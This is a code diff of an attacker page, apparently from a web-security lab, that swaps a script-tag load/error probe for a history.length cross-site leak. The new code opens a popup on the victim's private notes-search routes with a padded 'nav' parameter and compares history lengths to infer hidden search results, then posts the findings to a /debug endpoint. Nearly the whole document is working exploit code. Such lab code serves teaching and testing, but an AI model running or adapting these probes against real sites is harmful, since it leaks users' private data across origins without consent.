@@ -1,131 +1,21 @@
-const form = document.querySelector('#probeForm');
+const form = document.querySelector('#observationForm');
+const formError = document.querySelector('#formError');
 const result = document.querySelector('#result');
-const attackerCallback = document.querySelector('#attackerCallback');
-const rawBrowserEvent = document.querySelector('#rawBrowserEvent');
-const victimResponse = document.querySelector('#victimResponse');
-const repeatedObservation = document.querySelector('#repeatedObservation');
-const meaning = document.querySelector('#meaning');
-const probeRows = document.querySelector('#probeRows');
-const setupSurface = document.querySelector('#setupSurface');
-const setupChallenge = document.querySelector('#setupChallenge');
-const setupVictimRoute = document.querySelector('#setupVictimRoute');
-const comparisonRows = document.querySelector('#comparisonRows');
-const REPEAT_COUNT = 5;
-const LOAD_TIMEOUT_MS = 5000;
-const CANNOT_READ = ['response body', 'response headers', 'status code'];
+const victimEndpointsInput = document.querySelector('#victimEndpoints');
+const observationRows = document.querySelector('#observationRows');
+const runButtons = document.querySelectorAll('button[name="runCount"]');
+
+const DEFAULT_REPEAT_COUNT = 1;
+const EXTENDED_REPEAT_COUNT = 5;
+const NAVIGATION_WAIT_MS = 700;
+const RETURN_WAIT_MS = 250;
+const NAV_COMPONENT_LENGTH = 520;
+const CANNOT_READ = ['response body', 'response headers', 'HTTP status', 'ETag', 'Content-Length'];
 const CANNOT_OBSERVE = ['response body', 'response headers', 'HTTP status', 'ETag', 'Content-Length'];
+let measurementWindow = null;
 
-const OBSERVATION_DETAILS = {
-  'error event': {
-    callback: 'script.onerror',
-    meaning: 'stable error callback. Compare with another challenge value.',
-  },
-  'load event': {
-    callback: 'script.onload',
-    meaning: 'stable load callback. Compare with another challenge value.',
-  },
-  timeout: {
-    callback: 'timeout',
-    meaning: 'unstable; rerun or compare again.',
-  },
-};
-
-const SURFACE_LABELS = {
-  account: 'CP3 account state',
-  resource: 'CP2 private collection',
-  search: 'CP1 private note search',
-};
-
-function victimRoute({ surface, value }) {
-  const encodedValue = encodeURIComponent(value);
-  if (surface === 'search') {
-    return `/me/notes/search?q=${encodedValue}`;
-  }
-  if (surface === 'resource') {
-    return `/me/collections/${encodedValue}`;
-  }
-  return `/me/dashboard?state=${encodedValue}`;
-}
-
-function setProbeSetup({ surface, values }) {
-  setupSurface.textContent = SURFACE_LABELS[surface] || surface;
-  setupChallenge.textContent = values.join(' vs ');
-  setupVictimRoute.textContent = values.map((value) => victimRoute({ surface, value })).join(' ; ');
-}
-
-function setResultPanel(summary) {
-  attackerCallback.textContent = summary.attackerCallback;
-  rawBrowserEvent.textContent = summary.rawBrowserEvent;
-  victimResponse.textContent = summary.victimResponse;
-  repeatedObservation.textContent = summary.repeatedObservation;
-  meaning.textContent = summary.meaning;
-}
-
-function renderProbeRows(probeResults) {
-  probeRows.replaceChildren();
-  probeResults.forEach((probeResult, index) => {
-    const detail = OBSERVATION_DETAILS[probeResult.behavior];
-    const row = document.createElement('tr');
-    const probeCell = document.createElement('td');
-    const callbackCell = document.createElement('td');
-    const eventCell = document.createElement('td');
-    const responseCell = document.createElement('td');
-
-    probeCell.textContent = `Probe ${index + 1}`;
-    callbackCell.textContent = detail.callback;
-    eventCell.textContent = `event.type = ${probeResult.eventType}`;
-    responseCell.textContent = 'unavailable';
-    row.append(probeCell, callbackCell, eventCell, responseCell);
-    probeRows.append(row);
-  });
-}
-
-function renderComparisonRows(results) {
-  comparisonRows.replaceChildren();
-  results.forEach(({ query, summary }) => {
-    const row = document.createElement('tr');
-    const valueCell = document.createElement('td');
-    const behaviorCell = document.createElement('td');
-    const stabilityCell = document.createElement('td');
-    const noteCell = document.createElement('td');
-
-    valueCell.textContent = query;
-    behaviorCell.textContent = summary.finalBehavior;
-    stabilityCell.textContent = summary.stability;
-    noteCell.textContent = 'Compare with another value; do not treat this as a direct answer.';
-    row.append(valueCell, behaviorCell, stabilityCell, noteCell);
-    comparisonRows.append(row);
-  });
-}
-
-function loadScript(src) {
-  return new Promise((resolve) => {
-    const script = document.createElement('script');
-    let settled = false;
-    const finish = (behavior, eventType) => {
-      if (settled) {
-        return;
-      }
-      settled = true;
-      window.clearTimeout(timer);
-      script.remove();
-      resolve({ behavior, eventType });
-    };
-    const timer = window.setTimeout(() => finish('timeout', 'timeout'), LOAD_TIMEOUT_MS);
-    script.src = src;
-    script.async = true;
-    script.onload = (event) => finish('load event', event.type);
-    script.onerror = (event) => finish('error event', event.type);
-    document.head.append(script);
-  });
-}
-
-async function record(observation) {
-  await fetch('/debug', {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json' },
-    body: JSON.stringify(observation),
-  });
+function wait(ms) {
+  return new Promise((resolve) => window.setTimeout(resolve, ms));
 }
 
 function victimOrigin() {
@@ -138,122 +28,215 @@ function victimOrigin() {
   return origin.origin;
 }
 
-async function runOneProbe({ surface, value, index }) {
-  const encodedSurface = encodeURIComponent(surface);
-  const encodedValue = encodeURIComponent(value);
-  const cacheKey = `${Date.now()}-${index}`;
-  const probeUrl = `${victimOrigin()}/private/probe.js?guard=etag-length&surface=${encodedSurface}&value=${encodedValue}&cacheKey=${cacheKey}`;
-
-  await loadScript(probeUrl);
-  return loadScript(probeUrl);
-}
-
-async function runObservation({ surface, query }) {
-  const probeResults = [];
-  for (let index = 0; index < REPEAT_COUNT; index += 1) {
-    const probeResult = await runOneProbe({ surface, value: query, index });
-    probeResults.push(probeResult);
+function readHistoryLength(popup) {
+  try {
+    return popup.history.length;
+  } catch {
+    return null;
   }
-  const observations = probeResults.map((probeResult) => probeResult.behavior);
-  const summary = summarizeBehavior(observations);
-  return { observations, probeResults, query, summary };
 }
 
-function summarizeBehavior(observations) {
-  const counts = observations.reduce((accumulator, observation) => {
-    accumulator[observation] = (accumulator[observation] || 0) + 1;
-    return accumulator;
-  }, {});
-  const [dominantBehavior, dominantCount] = Object.entries(counts)
-    .sort((left, right) => right[1] - left[1])[0] || ['unstable', 0];
+function openMeasurementWindow() {
+  if (!measurementWindow || measurementWindow.closed) {
+    measurementWindow = window.open('about:blank', 'lab06_measure_window', 'popup,width=520,height=420');
+  } else {
+    measurementWindow.focus();
+  }
+  return measurementWindow;
+}
 
-  if (dominantCount === REPEAT_COUNT) {
-    const detail = OBSERVATION_DETAILS[dominantBehavior];
-    if (dominantBehavior === 'timeout') {
-      return {
-        attackerMessage: `best repeated message was ${dominantCount}/${REPEAT_COUNT}.`,
-        attackerCallback: 'mixed or timeout',
-        finalBehavior: 'unstable',
-        meaning: detail.meaning,
-        repeatedObservation: `best repeated message was ${dominantCount}/${REPEAT_COUNT}`,
-        rawBrowserEvent: 'no stable event.type',
-        stability: `${dominantCount}/${REPEAT_COUNT}`,
-        victimResponse: 'unavailable to attacker page',
-      };
+function routeWithNavigationComponent(endpoint) {
+  const url = new URL(endpoint, victimOrigin());
+  url.searchParams.set('nav', 'n'.repeat(NAV_COMPONENT_LENGTH));
+  return `${url.pathname}${url.search}`;
+}
+
+function measurementReturnUrl({ endpoint, phase, run }) {
+  const url = new URL('/measure.html', window.location.origin);
+  url.searchParams.set('phase', phase);
+  url.searchParams.set('run', String(run));
+  url.searchParams.set('route', endpoint);
+  url.searchParams.set('t', String(Date.now()));
+  return url.href;
+}
+
+async function navigateAndWait(target, url, delayMs) {
+  target.location.href = url;
+  await wait(delayMs);
+}
+
+function readVictimEndpoints() {
+  const endpoints = victimEndpointsInput.value
+    .split(/\r?\n/)
+    .map((line) => line.trim())
+    .filter(Boolean);
+
+  if (endpoints.length === 0) {
+    throw new Error('Enter at least one concrete victim path.');
+  }
+  if (endpoints.length > 8) {
+    throw new Error('Use a small bounded candidate set.');
+  }
+  for (const endpoint of endpoints) {
+    if (!endpoint.startsWith('/')) {
+      throw new Error('Each victim path must start with /.');
     }
+    if (endpoint.includes('{') || endpoint.includes('}')) {
+      throw new Error('Enter encoded concrete paths, not placeholder text.');
+    }
+    if (!endpoint.startsWith('/me/notes/search?')) {
+      throw new Error('Use private notes search paths copied from the victim app.');
+    }
+  }
+  return endpoints;
+}
 
+function renderObservationRows(observations) {
+  observationRows.replaceChildren();
+  observations.forEach((observation) => {
+    const row = document.createElement('tr');
+    const routeCell = document.createElement('td');
+    const runCell = document.createElement('td');
+    const initialCell = document.createElement('td');
+    const finalCell = document.createElement('td');
+    const deltaCell = document.createElement('td');
+    const outcomeCell = document.createElement('td');
+    const elapsedCell = document.createElement('td');
+
+    routeCell.textContent = observation.victimRoute;
+    runCell.textContent = String(observation.run);
+    initialCell.textContent = observation.initialHistoryLength === null ? 'unavailable' : String(observation.initialHistoryLength);
+    finalCell.textContent = observation.finalHistoryLength === null ? 'unavailable' : String(observation.finalHistoryLength);
+    deltaCell.textContent = observation.historyDelta === null ? 'unavailable' : String(observation.historyDelta);
+    outcomeCell.textContent = observation.navigationOutcome;
+    elapsedCell.textContent = String(Math.round(observation.elapsedMs));
+
+    row.append(routeCell, runCell, initialCell, finalCell, deltaCell, outcomeCell, elapsedCell);
+    observationRows.append(row);
+  });
+}
+
+async function measureRoute({ endpoint, measurementTarget, run }) {
+  const startedAt = performance.now();
+  if (!measurementTarget || measurementTarget.closed) {
     return {
-      attackerMessage: `${dominantCount}/${REPEAT_COUNT} probes fired ${detail.callback}.`,
-      attackerCallback: detail.callback,
-      finalBehavior: `stable ${dominantBehavior}`,
-      meaning: detail.meaning,
-      rawBrowserEvent: `event.type = ${dominantBehavior === 'error event' ? 'error' : 'load'}`,
-      repeatedObservation: `${dominantCount}/${REPEAT_COUNT} probes produced the same message.`,
-      stability: `${dominantCount}/${REPEAT_COUNT}`,
-      victimResponse: 'unavailable to attacker page',
+      elapsedMs: performance.now() - startedAt,
+      finalHistoryLength: null,
+      historyDelta: null,
+      initialHistoryLength: null,
+      navigationOutcome: 'window blocked',
+      run,
+      victimRoute: endpoint,
     };
   }
 
+  const measuredEndpoint = routeWithNavigationComponent(endpoint);
+  const url = `${victimOrigin()}${measuredEndpoint}`;
+  let initialHistoryLength = null;
+  let finalHistoryLength = null;
+  let navigationOutcome = 'measured';
+
+  try {
+    await navigateAndWait(measurementTarget, url, NAVIGATION_WAIT_MS);
+    await navigateAndWait(measurementTarget, measurementReturnUrl({ endpoint, phase: 'initial', run }), RETURN_WAIT_MS);
+    initialHistoryLength = readHistoryLength(measurementTarget);
+
+    await navigateAndWait(measurementTarget, url, NAVIGATION_WAIT_MS);
+    await navigateAndWait(measurementTarget, measurementReturnUrl({ endpoint, phase: 'final', run }), RETURN_WAIT_MS);
+    finalHistoryLength = readHistoryLength(measurementTarget);
+  } catch {
+    navigationOutcome = 'measurement interrupted';
+  }
+
+  const historyDelta = initialHistoryLength === null || finalHistoryLength === null
+    ? null
+    : finalHistoryLength - initialHistoryLength;
+
   return {
-    attackerMessage: `best repeated message was ${dominantCount}/${REPEAT_COUNT}.`,
-    attackerCallback: 'mixed or timeout',
-    finalBehavior: 'unstable',
-    meaning: 'unstable; rerun or compare again.',
-    rawBrowserEvent: 'no stable event.type',
-    repeatedObservation: `best repeated message was ${dominantCount}/${REPEAT_COUNT}`,
-    stability: `${dominantCount}/${REPEAT_COUNT}`,
-    victimResponse: 'unavailable to attacker page',
+    elapsedMs: performance.now() - startedAt,
+    finalHistoryLength,
+    historyDelta,
+    initialHistoryLength,
+    navigationOutcome,
+    run,
+    victimRoute: endpoint,
   };
+}
+
+async function record(observation) {
+  await fetch('/debug', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(observation),
+  });
+}
+
+async function runObservations({ endpoints, measurementTarget, repeatCount }) {
+  const observations = [];
+  for (const endpoint of endpoints) {
+    for (let run = 1; run <= repeatCount; run += 1) {
+      const observation = await measureRoute({ endpoint, measurementTarget, run });
+      observations.push(observation);
+      renderObservationRows(observations);
+    }
+  }
+  return observations;
+}
+
+function setRunningState(isRunning) {
+  runButtons.forEach((button) => {
+    button.disabled = isRunning;
+  });
+  victimEndpointsInput.disabled = isRunning;
+}
+
+function selectedRepeatCount(submitter) {
+  const requested = Number.parseInt(submitter?.value || String(DEFAULT_REPEAT_COUNT), 10);
+  return requested === EXTENDED_REPEAT_COUNT ? EXTENDED_REPEAT_COUNT : DEFAULT_REPEAT_COUNT;
 }
 
 form.addEventListener('submit', async (event) => {
   event.preventDefault();
-  const surface = document.querySelector('#surface').value;
-  const query = document.querySelector('#query').value;
-  const queryB = document.querySelector('#queryB').value.trim();
-  const values = [query, queryB].filter(Boolean);
+  observationRows.replaceChildren();
+  formError.hidden = true;
+  formError.textContent = '';
+  result.textContent = '';
 
-  setProbeSetup({ surface, values });
-  setResultPanel({
-    attackerCallback: 'running probes',
-    meaning: 'Observation is in progress.',
-    rawBrowserEvent: 'waiting for event.type',
-    repeatedObservation: `0/${REPEAT_COUNT} probes completed.`,
-    victimResponse: 'unavailable to attacker page',
-  });
-  probeRows.replaceChildren();
-  comparisonRows.replaceChildren();
-
-  const results = [];
-  for (const value of values) {
-    const run = await runObservation({ surface, query: value });
-    results.push(run);
-    if (value === query) {
-      renderProbeRows(run.probeResults);
-      setResultPanel(run.summary);
-    }
-    renderComparisonRows(results);
+  let endpoints;
+  try {
+    endpoints = readVictimEndpoints();
+  } catch (error) {
+    formError.textContent = error.message;
+    formError.hidden = false;
+    return;
   }
 
-  const primary = results[0];
+  const repeatCount = selectedRepeatCount(event.submitter);
+  const measurementTarget = openMeasurementWindow();
+  if (!measurementTarget) {
+    formError.textContent = 'The measurement window was blocked. Allow popups for this attacker origin, then run again.';
+    formError.hidden = false;
+    return;
+  }
 
-  const observation = {
-    attackerMessage: primary.summary.attackerMessage,
-    cannotRead: CANNOT_READ,
+  setRunningState(true);
+  let observations = [];
+  try {
+    observations = await runObservations({ endpoints, measurementTarget, repeatCount });
+  } catch (error) {
+    formError.textContent = error.message || 'Measurement interrupted.';
+    formError.hidden = false;
+    return;
+  } finally {
+    setRunningState(false);
+  }
+  const output = {
     cannotObserve: CANNOT_OBSERVE,
-    comparison: results.map((item) => ({
-      finalBehavior: item.summary.finalBehavior,
-      query: item.query,
-      stability: item.summary.stability,
-    })),
-    finalBehavior: primary.summary.finalBehavior,
-    observations: primary.observations,
-    query,
-    repeatCount: REPEAT_COUNT,
-    stability: primary.summary.stability,
-    surface,
-    victimRoute: victimRoute({ surface, value: query }),
+    cannotRead: CANNOT_READ,
+    observations,
+    repeatCount,
+    victimRoutes: endpoints,
   };
-  result.textContent = JSON.stringify(observation, null, 2);
-  await record(observation);
+  result.textContent = JSON.stringify(output, null, 2);
+  await record(output);
 });
